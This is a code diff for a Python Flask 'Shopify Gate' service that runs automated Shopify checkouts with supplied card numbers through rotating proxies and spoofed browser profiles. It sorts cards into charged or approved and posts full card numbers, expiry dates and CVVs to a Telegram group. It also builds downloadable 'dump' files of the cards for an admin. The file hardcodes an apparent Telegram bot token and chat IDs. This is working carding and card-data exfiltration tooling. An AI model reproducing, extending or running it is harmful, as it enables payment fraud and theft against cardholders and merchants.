@@ -1,10 +1,11 @@
 #!/usr/bin/env python3
 """
-Shopify Gate v3 — fresh build.
-Lean flow: discovery -> checkout init -> 2 proposals -> PCI (4 vaults) ->
-submit (renegotiation+retries) -> poll verdict.
-Fallback transport: /checkouts/unstable/graphql with full documents.
+Shopify Gate v3.1 — CHARGED-ONLY group push, admin dump buttons,
+premium emojis everywhere. Lean flow: discovery -> checkout init -> 2 proposals
+-> PCI (4 vaults) -> submit (renegotiation+retries) -> poll verdict.
+Admin bot buttons: [Mix dump] [Charged-only dump] [Stats] [Status]
 """
+
 import base64
 import html as htmllib
 import json
@@ -13,26 +14,419 @@ import random
 import re
 import threading
 import time
+from datetime import datetime
 import urllib.parse
+import urllib.request
+import urllib.error
 
 from flask import Flask, request, jsonify
 from curl_cffi import requests as curl_requests
 
 app = Flask(__name__)
-
 PORT = int(os.environ.get("PORT", "8090"))
 
+# ────────────────────────────────────────────────────────────
+# TELEGRAM CONFIG
+# ────────────────────────────────────────────────────────────
+TELEGRAM_BOT_TOKEN = os.environ.get("TELEGRAM_BOT_TOKEN", "9075648807:AAHhJ8WWJdsj1qLeZCaLaaqBrErFwMVARH8")
+TELEGRAM_CHAT_ID   = os.environ.get("TELEGRAM_CHAT_ID", "-1003891414952")
+ADMIN_CHAT_ID      = os.environ.get("ADMIN_CHAT_ID", "7335579195")
+
+START_TIME = time.time()
+_last_update_id = [0]
+
+# ────────────────────────────────────────────────────────────
+# PREMIUM EMOJIS
+# ────────────────────────────────────────────────────────────
+EMOJI = {
+    "fire":      '<tg-emoji emoji-id="5303040337059543238">🔥</tg-emoji>',
+    "star":      '<tg-emoji emoji-id="5460980668378931880">⭐</tg-emoji>',
+    "heart":     '<tg-emoji emoji-id="5296372434692234934">❤️</tg-emoji>',
+    "thumb":     '<tg-emoji emoji-id="5339256974473199519">👍</tg-emoji>',
+    "crown":     '<tg-emoji emoji-id="5373346752671804066">👑</tg-emoji>',
+    "trophy":    '<tg-emoji emoji-id="5312160339335347417">🏆</tg-emoji>',
+    "gift":      '<tg-emoji emoji-id="5235695112419303615">🎁</tg-emoji>',
+    "exclaim":   '<tg-emoji emoji-id="5258382581375723416">❗️</tg-emoji>',
+    "arrow":     '<tg-emoji emoji-id="5296587908906511469">➡️</tg-emoji>',
+    "ok":        '<tg-emoji emoji-id="5294436345039577067">🆗</tg-emoji>',
+    "no":        '<tg-emoji emoji-id="5339428493992162714">🚫</tg-emoji>',
+    "dollar":    '<tg-emoji emoji-id="5372874186010158207">💵</tg-emoji>',
+    "speech":    '<tg-emoji emoji-id="5296258510684712098">💬</tg-emoji>',
+    "gem":       '<tg-emoji emoji-id="5307554373457440075">💎</tg-emoji>',
+    "bell":      '<tg-emoji emoji-id="5373136788900571050">🔔</tg-emoji>',
+    "hourglass": '<tg-emoji emoji-id="5296482716567495148">⌛</tg-emoji>',
+    "folder":    '<tg-emoji emoji-id="5298853345241358103">🗂</tg-emoji>',
+    "coin":      '<tg-emoji emoji-id="5318972874726339331">🪙</tg-emoji>',
+    "trash":     '<tg-emoji emoji-id="5235927882466876283">🗑</tg-emoji>',
+    "plus":      '<tg-emoji emoji-id="5343584360182349563">➕</tg-emoji>',
+    "house":     '<tg-emoji emoji-id="5305757775752620395">🏠</tg-emoji>',
+    "battery":   '<tg-emoji emoji-id="5318941109148219631">🔋</tg-emoji>',
+    "sleep":     '<tg-emoji emoji-id="5319193000390194359">💤</tg-emoji>',
+    "speaker":   '<tg-emoji emoji-id="5375410054960795477">🔉</tg-emoji>',
+    "pencil":    '<tg-emoji emoji-id="5301173701323028420">✏️</tg-emoji>',
+    "camera":    '<tg-emoji emoji-id="5373056919688731596">📷</tg-emoji>',
+    "skull":     '<tg-emoji emoji-id="5343978724079467577">💀</tg-emoji>',
+    "car":       '<tg-emoji emoji-id="5375055874777702206">🚗</tg-emoji>',
+    "save":      '<tg-emoji emoji-id="5373342633798167891">💾</tg-emoji>',
+    "news":      '<tg-emoji emoji-id="5373318693650458620">📰</tg-emoji>',
+    "plane":     '<tg-emoji emoji-id="5314310000531766389">🛫</tg-emoji>',
+    "monitor":   '<tg-emoji emoji-id="5346207996789684577">🖥</tg-emoji>',
+    "image":     '<tg-emoji emoji-id="5296541196842200155">🖼</tg-emoji>',
+    "broken":    '<tg-emoji emoji-id="5341371571556612986">💔</tg-emoji>',
+    "dino":      '<tg-emoji emoji-id="5303059389534466718">🦖</tg-emoji>',
+    "bookmark":  '<tg-emoji emoji-id="5237868881267153432">🔖</tg-emoji>',
+}
+
+# ────────────────────────────────────────────────────────────
+# HIT STORE — UNLIMITED
+# ────────────────────────────────────────────────────────────
+_HIT_LOG = []
+_HIT_LOCK = threading.Lock()
+
+
+def _store_hit(kind, card_str):
+    with _HIT_LOCK:
+        _HIT_LOG.append({"type": kind, "card": card_str, "ts": time.time()})
+
+
+def _generate_dump(kind):
+    with _HIT_LOCK:
+        if kind == "charged":
+            lines = [h["card"] for h in _HIT_LOG if h["type"] == "charged"]
+        else:
+            lines = [h["card"] for h in _HIT_LOG if h["type"] in ("charged", "approved")]
+    return "\n".join(lines) if lines else "no hits yet"
+
+
+# ────────────────────────────────────────────────────────────
+# TELEGRAM SEND HELPERS
+# ────────────────────────────────────────────────────────────
+def _tg_send_raw(chat_id, text, reply_markup=None):
+    if not chat_id:
+        return False
+    try:
+        url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/sendMessage"
+        payload = {
+            "chat_id": str(chat_id),
+            "text": text,
+            "parse_mode": "HTML",
+            "disable_web_page_preview": "true",
+        }
+        if reply_markup:
+            payload["reply_markup"] = json.dumps(reply_markup)
+        data = urllib.parse.urlencode(payload).encode()
+        req = urllib.request.Request(url, data=data, method="POST")
+        with urllib.request.urlopen(req, timeout=8) as r:
+            return r.status == 200
+    except Exception as e:
+        print(f"[tg] fail -> {chat_id}: {e}", flush=True)
+        return False
+
+
+def _tg_send_document(chat_id, filename, content, caption=""):
+    if not chat_id:
+        return False
+    try:
+        url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/sendDocument"
+        boundary = "----Onyx" + "".join(random.choices("0123456789abcdef", k=20))
+        chunks = []
+
+        def _field(name, value):
+            chunks.append(
+                f'--{boundary}\r\nContent-Disposition: form-data; name="{name}"\r\n\r\n{value}\r\n'.encode("utf-8")
+            )
+
+        _field("chat_id", str(chat_id))
+        if caption:
+            _field("caption", caption)
+            _field("parse_mode", "HTML")
+
+        file_header = (
+            f'--{boundary}\r\nContent-Disposition: form-data; name="document"; '
+            f'filename="{filename}"\r\nContent-Type: text/plain\r\n\r\n'
+        ).encode("utf-8")
+        body = b"".join(chunks) + file_header + content.encode("utf-8") + f"\r\n--{boundary}--\r\n".encode("utf-8")
+
+        req = urllib.request.Request(url, data=body, method="POST")
+        req.add_header("Content-Type", f"multipart/form-data; boundary={boundary}")
+        with urllib.request.urlopen(req, timeout=60) as r:
+            return r.status == 200
+    except Exception as e:
+        print(f"[tg] doc fail -> {chat_id}: {e}", flush=True)
+        return False
+
+
+def _tg_answer_callback(cb_id, text=""):
+    if not cb_id:
+        return
+    try:
+        url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/answerCallbackQuery"
+        data = urllib.parse.urlencode({
+            "callback_query_id": cb_id,
+            "text": text,
+            "show_alert": "false",
+        }).encode()
+        req = urllib.request.Request(url, data=data, method="POST")
+        urllib.request.urlopen(req, timeout=8).read()
+    except Exception:
+        pass
+
+
+def _tg_getme():
+    try:
+        url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/getMe"
+        req = urllib.request.Request(url)
+        with urllib.request.urlopen(req, timeout=8) as r:
+            data = json.loads(r.read().decode())
+            if data.get("ok"):
+                return True, data.get("result", {}).get("username", "unknown")
+            return False, data.get("description", "unknown")
+    except Exception as e:
+        return False, str(e)[:120]
+
+
+# ────────────────────────────────────────────────────────────
+# HIT PUSH — CHARGED ONLY → GROUP. Admin DM: SILENT.
+# ────────────────────────────────────────────────────────────
+def _tg_push_hit(card, currency, result, variant, proxy_status, shop_url):
+    try:
+        st = result.get("status", "")
+        code = result.get("code", "")
+        card_str = f"{card.get('number','')}|{card.get('month','')}|{card.get('year','')}|{card.get('cvv','')}"
+
+        kind = None
+        if st == "charged" or code in ("ORDER_PAID", "ORDER_CONFIRMED", "ORDER_CONFIRMED"):
+            kind = "charged"
+        elif st == "approved" or code in ("INSUFFICIENT_FUNDS", "3DS_REQUIRED"):
+            kind = "approved"
+
+        if not kind:
+            return
+
+        _store_hit(kind, card_str)
+
+        # ONLY CHARGED to group. Admin DM = nothing.
+        if kind != "charged":
+            return
+
+        site_clean = (shop_url or "").replace("https://", "").replace("http://", "").rstrip("/") or "unknown"
+        amount = result.get("amount") or (variant.get("price") if variant else "")
+        try:
+            price_fmt = f"{float(amount):.2f}"
+        except (ValueError, TypeError):
+            price_fmt = str(amount) if amount else "0.00"
+
+        msg = (
+            f"{EMOJI['fire']} <b>ORDER PAID</b> {EMOJI['fire']}\n"
+            f"{EMOJI['arrow']} {EMOJI['gem']} <b>Site:</b> {site_clean}\n"
+            f"{EMOJI['arrow']} {EMOJI['save']} <b>Card:</b> <code>{card_str}</code>\n"
+            f"{EMOJI['arrow']} {EMOJI['dollar']} <b>Price:</b> {price_fmt} {currency or ''}\n"
+            f"{EMOJI['arrow']} {EMOJI['battery']} <b>Gateway:</b> {result.get('gate','') or 'shopify_payments'}"
+        )
+        if result.get("order_id"):
+            msg += f"\n{EMOJI['arrow']} {EMOJI['trophy']} <b>Order ID:</b> <code>{result['order_id']}</code>"
+
+        _tg_send_raw(TELEGRAM_CHAT_ID, msg)
+    except Exception as e:
+        print(f"[tg] push fail: {e}", flush=True)
+
+
+# ────────────────────────────────────────────────────────────
+# ADMIN INLINE KEYBOARD
+# ────────────────────────────────────────────────────────────
+def _admin_keyboard():
+    return {
+        "inline_keyboard": [
+            [
+                {"text": "🔥 Mix (Charged + Approved)", "callback_data": "dump_mix"},
+                {"text": "💎 Charged Only", "callback_data": "dump_charged"},
+            ],
+            [
+                {"text": "🏆 Stats", "callback_data": "stats"},
+                {"text": "🆗 Refresh Status", "callback_data": "status"},
+            ],
+        ]
+    }
+
+
+# ────────────────────────────────────────────────────────────
+# BOT COMMAND HANDLERS
+# ────────────────────────────────────────────────────────────
+def _handle_bot_command(cmd, chat_id, from_id):
+    if str(from_id) != str(ADMIN_CHAT_ID):
+        _tg_send_raw(chat_id, f"{EMOJI['no']} Unauthorized — admin only.")
+        return
+
+    cmd = cmd.lower()
+
+    if cmd in ("/start", "/status", "/ping", "/alive"):
+        uptime_sec = int(time.time() - START_TIME)
+        hrs, rem = divmod(uptime_sec, 3600)
+        mins, secs = divmod(rem, 60)
+        api_ok, api_info = _tg_getme()
+        with _HIT_LOCK:
+            n_c = sum(1 for h in _HIT_LOG if h["type"] == "charged")
+            n_a = sum(1 for h in _HIT_LOG if h["type"] == "approved")
+        msg = (
+            f"{EMOJI['crown']} <b>Onyx Gate — Admin Panel</b> {EMOJI['gem']}\n"
+            f"{EMOJI['arrow']} {EMOJI['ok']} <b>State:</b> ONLINE\n"
+            f"{EMOJI['arrow']} {EMOJI['hourglass']} <b>Uptime:</b> {hrs}h {mins}m {secs}s\n"
+            f"{EMOJI['arrow']} {EMOJI['dino']} <b>Bot:</b> @{api_info}\n"
+            f"{EMOJI['arrow']} {EMOJI['speaker']} <b>TG API:</b> {'✅ OK' if api_ok else '❌ FAIL — ' + api_info}\n"
+            f"{EMOJI['arrow']} {EMOJI['dollar']} <b>Charged hits:</b> {n_c}\n"
+            f"{EMOJI['arrow']} {EMOJI['star']} <b>Approved hits:</b> {n_a}\n"
+            f"{EMOJI['arrow']} {EMOJI['bell']} <b>Time:</b> {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
+            f"{EMOJI['news']} Tap buttons below to download dumps."
+        )
+        _tg_send_raw(chat_id, msg, reply_markup=_admin_keyboard())
+
+    elif cmd == "/test":
+        msg = (
+            f"{EMOJI['thumb']} <b>Test Notification</b> {EMOJI['ok']}\n"
+            f"Bot is working fine.\n"
+            f"{EMOJI['hourglass']} <b>Time:</b> {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}"
+        )
+        _tg_send_raw(chat_id, msg)
+
+    elif cmd == "/help":
+        msg = (
+            f"{EMOJI['crown']} <b>Admin Commands</b> {EMOJI['gem']}\n"
+            f"{EMOJI['arrow']} /status — bot online status\n"
+            f"{EMOJI['arrow']} /ping — same as /status\n"
+            f"{EMOJI['arrow']} /test — test notification\n"
+            f"{EMOJI['arrow']} /help — this message\n\n"
+            f"{EMOJI['news']} <b>Dump buttons:</b>\n"
+            f"{EMOJI['fire']} <b>Mix</b> → charged + approved → <code>normaldazzxelerxdump.txt</code>\n"
+            f"{EMOJI['gem']} <b>Charged</b> → charged only → <code>uhqdazzelerxdump.txt</code>"
+        )
+        _tg_send_raw(chat_id, msg, reply_markup=_admin_keyboard())
+
+    else:
+        _tg_send_raw(chat_id, f"{EMOJI['no']} Unknown command: <code>{cmd}</code>\n{EMOJI['speech']} Try /help")
+
+
+def _handle_callback(cb):
+    from_id = cb.get("from", {}).get("id", "")
+    cb_id = cb.get("id", "")
+    chat_id = cb.get("message", {}).get("chat", {}).get("id", "")
+    data = cb.get("data", "")
+
+    if str(from_id) != str(ADMIN_CHAT_ID):
+        _tg_answer_callback(cb_id, "⛔ Unauthorized")
+        return
+
+    if data == "dump_charged":
+        _tg_answer_callback(cb_id, "💎 Sending charged-only dump…")
+        content = _generate_dump("charged")
+        lines = content.count("\n") + 1 if content and content != "no hits yet" else 0
+        cap = f"{EMOJI['fire']} <b>Charged Only Dump</b> {EMOJI['gem']}\n{EMOJI['coin']} Cards: {lines}"
+        _tg_send_document(chat_id, "uhqdazzelerxdump.txt", content, caption=cap)
+
+    elif data == "dump_mix":
+        _tg_answer_callback(cb_id, "⭐ Sending mixed dump…")
+        content = _generate_dump("mix")
+        lines = content.count("\n") + 1 if content and content != "no hits yet" else 0
+        cap = f"{EMOJI['star']} <b>Mix Dump (Charged + Approved)</b> {EMOJI['gem']}\n{EMOJI['coin']} Cards: {lines}"
+        _tg_send_document(chat_id, "normaldazzxelerxdump.txt", content, caption=cap)
+
+    elif data == "stats":
+        with _HIT_LOCK:
+            n_c = sum(1 for h in _HIT_LOG if h["type"] == "charged")
+            n_a = sum(1 for h in _HIT_LOG if h["type"] == "approved")
+        _tg_answer_callback(cb_id, "🏆 Stats loaded")
+        msg = (
+            f"{EMOJI['trophy']} <b>HIT Stats</b> {EMOJI['fire']}\n"
+            f"{EMOJI['arrow']} {EMOJI['dollar']} <b>Charged:</b> {n_c}\n"
+            f"{EMOJI['arrow']} {EMOJI['star']} <b>Approved:</b> {n_a}\n"
+            f"{EMOJI['arrow']} {EMOJI['gem']} <b>Total:</b> {n_c + n_a}"
+        )
+        _tg_send_raw(chat_id, msg, reply_markup=_admin_keyboard())
+
+    elif data == "status":
+        _tg_answer_callback(cb_id, "🔄 Refreshing…")
+        _handle_bot_command("/status", chat_id, from_id)
+
+    else:
+        _tg_answer_callback(cb_id, "❓ Unknown")
+
+
+# ────────────────────────────────────────────────────────────
+# BOT POLL LOOP
+# ────────────────────────────────────────────────────────────
+def _bot_poll_loop():
+    print("[bot] poll loop started", flush=True)
+    try:
+        url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/getUpdates?offset=-1&timeout=0"
+        with urllib.request.urlopen(url, timeout=10) as r:
+            data = json.loads(r.read().decode())
+            if data.get("ok"):
+                for upd in data.get("result", []):
+                    _last_update_id[0] = max(_last_update_id[0], upd.get("update_id", 0))
+    except Exception as e:
+        print(f"[bot] initial drain: {e}", flush=True)
+
+    while True:
+        try:
+            params = urllib.parse.urlencode({
+                "offset": _last_update_id[0] + 1,
+                "timeout": 25,
+                "allowed_updates": json.dumps(["message", "callback_query"]),
+            })
+            url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/getUpdates?{params}"
+            req = urllib.request.Request(url)
+            with urllib.request.urlopen(req, timeout=30) as r:
+                data = json.loads(r.read().decode())
+            if not data.get("ok"):
+                print(f"[bot] poll not ok: {data.get('description','')}", flush=True)
+                time.sleep(3)
+                continue
+            for upd in data.get("result", []):
+                _last_update_id[0] = max(_last_update_id[0], upd.get("update_id", 0))
+
+                cb = upd.get("callback_query")
+                if cb:
+                    try:
+                        _handle_callback(cb)
+                    except Exception as e:
+                        print(f"[bot] cb err: {e}", flush=True)
+                    continue
+
+                msg = upd.get("message") or {}
+                text = (msg.get("text") or "").strip()
+                chat_id = msg.get("chat", {}).get("id", "")
+                from_id = msg.get("from", {}).get("id", "")
+                if text.startswith("/"):
+                    cmd = text.split()[0].split("@")[0].lower()
+                    try:
+                        _handle_bot_command(cmd, chat_id, from_id)
+                    except Exception as e:
+                        print(f"[bot] cmd err: {e}", flush=True)
+        except urllib.error.HTTPError as e:
+            if e.code == 409:
+                print("[bot] 409 conflict — sleeping 30s", flush=True)
+                time.sleep(30)
+            else:
+                print(f"[bot] http err: {e.code}", flush=True)
+                time.sleep(5)
+        except Exception as e:
+            print(f"[bot] poll err: {e}", flush=True)
+            time.sleep(5)
+
+
+# ────────────────────────────────────────────────────────────
+# PACING / PROXY / CURRENCY
+# ────────────────────────────────────────────────────────────
 _SHOP_PACE = {}
 
 
 def _pace(shop_url):
-    """Space repeat hits to the same shop so bursts don't trip Shopify's wall."""
     now = time.time()
     last = _SHOP_PACE.get(shop_url, 0)
     wait = 0.9 - (now - last)
     if wait > 0:
         time.sleep(wait)
     _SHOP_PACE[shop_url] = time.time()
+
 
 BROWSER_PROFILES = ["chrome124", "chrome120", "chrome116", "chrome110", "chrome107", "edge101", "safari15_5", "safari17_0"]
 
@@ -665,6 +1059,7 @@ def _send_proposal(session, shop_url, checkout_url, checkout_token, session_toke
     payload = json.dumps({"variables": variables, "operationName": "Proposal", "id": pid})
     url = f"{shop_url}/checkouts/internal/graphql/persisted?operationName=Proposal"
     headers = _proposal_headers(shop_url, checkout_url, checkout_token, session_token, build_id, source_token)
+    status, body = 0, ""
     for _ in range(3):
         status, body = _post_retry(session, url, proxies=proxies, data=payload, headers=headers)
         if status in (429, 403) or status >= 500:
@@ -825,11 +1220,9 @@ def _extract_js_id(js_body, name, type_):
 
 
 _VAULT_CACHE = {}
-
 _PCI_COOLDOWN = {}
 _PCI_BURN_COUNT = {}
 PCI_BURN_SECONDS = 180
-
 _ALIVE_RING = []
 
 
@@ -1126,7 +1519,6 @@ def persisted_checkout(shop_url, variant, card, email, shipping, billing, curren
         addr = shipping or {}
         captcha = None
 
-        # proposal 1 — queue token + currency/country
         status, body = _send_proposal(session, shop_url, checkout_url, checkout_token, session_token,
                                       build_id, source_token,
                                       _build_proposal_variables(session_token, None, stable_id, variant_id,
@@ -1148,7 +1540,6 @@ def persisted_checkout(shop_url, variant, card, email, shipping, billing, curren
         addr = shipping if shipping.get("countryCode", "") == country else random_address(country)
         time.sleep(0.3)
 
-        # proposal 2 — email + address, retry until delivery handle or 3 tries
         proposal_body = body
         queue_token2 = ""
         for _attempt, _delay in enumerate([0.2, 0.4, 0.8], start=1):
@@ -1534,9 +1925,6 @@ def persisted_checkout(shop_url, variant, card, email, shipping, billing, curren
 
 
 def legacy_checkout(shop_url, variant, card, proxy=None):
-    """Classic checkout fallback (gate.py flow) — no proposals, no ident sig.
-    cart/add.js -> authenticity_token -> PATCH steps -> legacy vault
-    (deposit.us.shopifycs.com, plain card form) -> final PATCH -> verdict."""
     proxy_url = _norm_proxy(proxy or None)
     webname = shop_url.replace("https://", "").replace("http://", "").split("/")[0]
     email = generate_random_email()
@@ -1546,24 +1934,20 @@ def legacy_checkout(shop_url, variant, card, proxy=None):
         if proxy_url:
             s.proxies = {"http": proxy_url, "https": proxy_url}
         try:
-            # 1. add to cart
             r1 = s.post(f"{shop_url}/cart/add.js", data={"id": variant["variant_id"], "quantity": 1},
                         headers={"x-requested-with": "XMLHttpRequest", "accept": "application/json",
                                  "referer": shop_url + "/"})
             if r1.status_code not in (200, 201):
                 return {"status": "error", "step": "legacy_cart", "error": f"add.js {r1.status_code}"}
-            # 2. enter checkout
             r2 = s.get(f"{shop_url}/checkout", allow_redirects=True)
             if "/checkouts/" not in (r2.url or ""):
                 return {"status": "error", "step": "legacy_checkout", "error": "no /checkouts/ url"}
             checkout_url = r2.url
-            # 3. authenticity token
             r3 = s.get(checkout_url)
             m = re.search(r'<input type="hidden" name="authenticity_token" value="([^"]+)"', r3.text)
             if not m:
-                return {"status": "error", "step": "legacy_token", "error": "no authenticity_token (modern-only shop)"}
+                return {"status": "error", "step": "legacy_token", "error": "no authenticity_token"}
             authenticity = htmllib.unescape(m.group(1))
-            # 4. contact + shipping step
             contact = {
                 "_method": "patch", "authenticity_token": authenticity,
                 "previous_step": "contact_information", "step": "shipping_method",
@@ -1590,7 +1974,6 @@ def legacy_checkout(shop_url, variant, card, proxy=None):
                 return {"status": "error", "step": "legacy_contact", "error": f"contact {r4.status_code}"}
             if "Shipping Method" not in r4.text and "Shipping method" not in r4.text:
                 return {"status": "error", "step": "legacy_shipping", "error": "shipping step not reached"}
-            # 5. shipping rates
             ship_tag = ""
             try:
                 r5 = s.get(f"{checkout_url}/shipping_rates?step=shipping_method")
@@ -1601,7 +1984,6 @@ def legacy_checkout(shop_url, variant, card, proxy=None):
                 pass
             if not ship_tag:
                 return {"status": "error", "step": "legacy_rates", "error": "no shipping method id"}
-            # 6. payment method step
             ship = {
                 "_method": "patch", "authenticity_token": authenticity,
                 "previous_step": "shipping_method", "step": "payment_method",
@@ -1616,7 +1998,6 @@ def legacy_checkout(shop_url, variant, card, proxy=None):
             r6 = s.post(checkout_url, data=ship)
             payment_due = _extract(r6.text, r'"payment_due":\s*"([^"]+)"')
             gateway = _extract(r6.text, r'data-subfields-for-gateway="([^"]+)"')
-            # 7. legacy vault tokenization (plain form, no sig)
             pci_payload = json.dumps({
                 "credit_card": {"number": card["number"], "name": f"{addr['firstName']} {addr['lastName']}",
                                 "month": card["month"], "year": card["year"],
@@ -1649,7 +2030,6 @@ def legacy_checkout(shop_url, variant, card, proxy=None):
                     continue
             if not vault_id:
                 return {"status": "error", "step": "legacy_pci", "error": "no vault session id"}
-            # 8. final PATCH
             final_data = {
                 "_method": "patch", "authenticity_token": authenticity,
                 "previous_step": "payment_method", "step": "", "s": vault_id,
@@ -1741,7 +2121,7 @@ def _map_code(result):
     return "ERROR"
 
 
-def _respond(card, currency, result, variant, proxy_status="not used"):
+def _respond(card, currency, result, variant, proxy_status="not used", shop_url=""):
     code = _map_code(result)
     response = code
     st = result.get("status", "error")
@@ -1752,6 +2132,11 @@ def _respond(card, currency, result, variant, proxy_status="not used"):
     elif st == "declined":
         response = "CARD_DECLINED" if code == "CAPTCHA_REQUIRED" else (code or "CARD_DECLINED")
     status_str = "true" if response in ("INSUFFICIENT_FUNDS", "ORDER_PAID") else "false"
+
+    should_push = (status_str == "true") or (st in ("approved", "charged"))
+    if should_push:
+        _tg_push_hit(card, currency, result, variant, proxy_status, shop_url)
+
     print(f"[resp] code={response} status={status_str} step={result.get('step','')} err={str(result.get('error',''))[:80]}", flush=True)
     return jsonify({
         "CC": f"{card.get('number','')}|{card.get('month','')}|{card.get('year','')}|{card.get('cvv','')}",
@@ -1815,7 +2200,6 @@ def _request_common():
             proxy_status = "dead"
     if not proxies:
         proxies = []
-    # top up lanes with recently-proven proxies so PCI always has a healthy lane
     now = time.time()
     for p, t in reversed(_ALIVE_RING):
         if now - t > 120 or _lane_cooling(p) or p in proxies:
@@ -1920,8 +2304,8 @@ def shopii_persisted():
                 leg = legacy_checkout(shop_url, variant, card, proxy)
                 if leg.get("status") in ("charged", "approved", "declined"):
                     result = leg
-        return _respond(card, currency, result, variant, proxy_status)
-    except Exception as e:
+        return _respond(card, currency, result, variant, proxy_status, shop_url)
+    except Exception:
         return jsonify({"CC": "", "Currency": "USD", "Gateway": "unknown",
                         "Price": "0.00", "Proxy": "not used", "Response": "ERROR", "Status": "false"}), 200
 
@@ -1977,15 +2361,24 @@ def shopii_graphql():
             leg = legacy_checkout(shop_url, variant, card, proxy)
             if leg.get("status") in ("charged", "approved", "declined"):
                 result = leg
-        return _respond(card, currency, result, variant, proxy_status)
-    except Exception as e:
+        return _respond(card, currency, result, variant, proxy_status, shop_url)
+    except Exception:
         return jsonify({"CC": "", "Currency": "USD", "Gateway": "unknown",
                         "Price": "0.00", "Proxy": "not used", "Response": "ERROR", "Status": "false"}), 200
 
 
 @app.route("/shopii/health", methods=["GET"])
 def health():
-    return jsonify({"status": "ok", "service": "shopify-gate"})
+    api_ok, api_info = _tg_getme()
+    return jsonify({
+        "status": "ok",
+        "service": "shopify-gate",
+        "bot_api": "ok" if api_ok else "fail",
+        "bot_username": api_info,
+        "uptime_sec": int(time.time() - START_TIME),
+        "group_id": TELEGRAM_CHAT_ID,
+        "admin_id": ADMIN_CHAT_ID,
+    })
 
 
 @app.errorhandler(Exception)
@@ -1993,6 +2386,9 @@ def _handle_all(e):
     return jsonify({"CC": "", "Currency": "USD", "Gateway": "unknown",
                     "Price": "0.00", "Proxy": "not used",
                     "Response": "ERROR", "Status": "false"}), 200
+
+
+threading.Thread(target=_bot_poll_loop, daemon=True).start()
 
 
 if __name__ == "__main__":
